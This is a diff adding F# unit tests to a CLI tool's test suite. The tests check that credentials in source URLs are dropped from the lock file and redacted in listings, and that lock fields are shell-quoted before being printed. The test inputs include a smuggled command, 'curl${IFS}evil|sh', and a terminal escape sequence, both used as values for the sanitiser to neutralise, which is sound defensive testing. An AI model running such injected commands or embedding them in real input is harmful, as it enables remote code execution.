@@ -489,7 +489,51 @@ let cliGroupTests =
 
                 match Weir.Contracts.readLock dir with
                 | Ok [ _; b ] -> Expect.equal b.Source (Some "acme/tools//lib/m.weir@main") "recorded after the add"
-                | other -> failtestf "unexpected lock: %A" other)
+                | other -> failtestf "unexpected lock: %A" other
+
+                // a URL's userinfo never reaches the lock or a listing
+                // [D:lock-no-userinfo]
+                Weir.Contracts.recordSource dir "module" "m" "https://deploy:s3cret@example.com/r/ --path lib/m.weir"
+
+                match Weir.Contracts.readLock dir with
+                | Ok [ _; b ] ->
+                    Expect.equal b.Source (Some "https://example.com/r/ --path lib/m.weir") "the credential is dropped"
+                | other -> failtestf "unexpected lock: %A" other
+
+                Expect.isFalse
+                    ((System.IO.File.ReadAllText(System.IO.Path.Combine(dir, "lock.json"))).Contains "s3cret")
+                    "nothing of it is in the file"
+
+                Expect.equal
+                    (Weir.Contracts.listRows (Some "module") [
+                        {
+                            elsewhere with
+                                Source = Some "https://deploy:s3cret@example.com/m.weir"
+                        }
+                    ])
+                    [ "module  m  0123456  https://***@example.com/m.weir" ]
+                    "a lock written by hand still lists redacted")
+        }
+        test "a lock field in a suggested command is one shell word [D:lock-print-sanitize]" {
+            Expect.equal (Weir.Contracts.shellWord "semver") "semver" "a plain name stays bare"
+
+            Expect.equal
+                (Weir.Contracts.shellWord "https://example.com/a_b/m.weir")
+                "https://example.com/a_b/m.weir"
+                "so does a plain URL"
+
+            Expect.equal (Weir.Contracts.shellWord "") "''" "an empty word is quoted"
+
+            Expect.equal
+                (Weir.Contracts.shellWord "m;curl${IFS}evil|sh")
+                "'m;curl${IFS}evil|sh'"
+                "shell syntax is quoted whole"
+
+            Expect.equal (Weir.Contracts.shellWord "a'b") "'a'\\''b'" "a quote cannot close the word"
+
+            Expect.isFalse
+                ((Weir.Contracts.shellWord "a\x1b]52;c\x07b").Contains "\x1b")
+                "and a control byte shows visibly"
         }
         test "list rows: one kind or all, sorted, aligned, a commit shortened" {
             let sigE = {
